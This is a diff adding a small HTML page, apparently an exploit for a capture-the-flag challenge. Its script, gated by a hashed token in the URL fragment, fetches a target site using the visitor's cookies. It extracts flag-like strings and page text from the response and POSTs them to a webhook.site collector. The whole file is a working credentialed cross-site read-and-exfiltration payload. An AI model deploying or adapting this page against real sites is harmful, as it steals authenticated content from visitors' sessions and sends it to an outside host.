@@ -1,0 +1,69 @@
+<!doctype html>
+<html lang="en">
+<meta charset="utf-8">
+<meta name="referrer" content="no-referrer">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Challenge check</title>
+<body>
+<p id="status">Waiting for the authorized challenge visit.</p>
+<script>
+(async function () {
+  const status = document.getElementById("status");
+  const params = new URLSearchParams(location.hash.slice(1));
+  const collectorId = params.get("id");
+  const presentedToken = params.get("go");
+  const expectedHash = "4f529014954a13c72e6a565d751e4b65b099f6c0f34d739546133b090a6dbec4";
+
+  async function digest(value) {
+    const bytes = new TextEncoder().encode(value);
+    const hash = await crypto.subtle.digest("SHA-256", bytes);
+    return Array.from(new Uint8Array(hash), function (byte) {
+      return byte.toString(16).padStart(2, "0");
+    }).join("");
+  }
+
+  async function report(data) {
+    await fetch(collector, {
+      method: "POST",
+      mode: "no-cors",
+      referrerPolicy: "no-referrer",
+      headers: { "Content-Type": "text/plain" },
+      body: JSON.stringify(data)
+    });
+  }
+
+  if (!collectorId || !/^[0-9a-f-]{36}$/i.test(collectorId) || !presentedToken || await digest(collectorId + "|" + presentedToken) !== expectedHash) {
+    status.textContent = "Idle.";
+    return;
+  }
+
+  const collector = "https://webhook.site/" + collectorId + "/collect";
+  status.textContent = "Checking the challenge page…";
+  try {
+    const response = await fetch("https://cats.is-course.ru/", {
+      credentials: "include",
+      mode: "cors",
+      cache: "no-store",
+      referrerPolicy: "no-referrer"
+    });
+    const html = await response.text();
+    const page = new DOMParser().parseFromString(html, "text/html");
+    const pageText = (page.body && page.body.textContent || "").trim();
+    const flagPattern = /[A-Za-z][A-Za-z0-9_-]{1,40}\{[^}\r\n]{1,200}\}/g;
+    const flags = Array.from(new Set((html.match(flagPattern) || []).concat(pageText.match(flagPattern) || [])));
+    await report({
+      kind: "page-result",
+      status: response.status,
+      title: page.title,
+      flags: flags,
+      text: pageText.slice(0, 3000)
+    });
+    status.textContent = "Check complete. The result was sent to the challenge webhook.";
+  } catch (error) {
+    await report({ kind: "fetch-error", name: error.name, message: String(error) });
+    status.textContent = "The browser could not read the challenge page; the error was recorded.";
+  }
+})();
+</script>
+</body>
+</html>
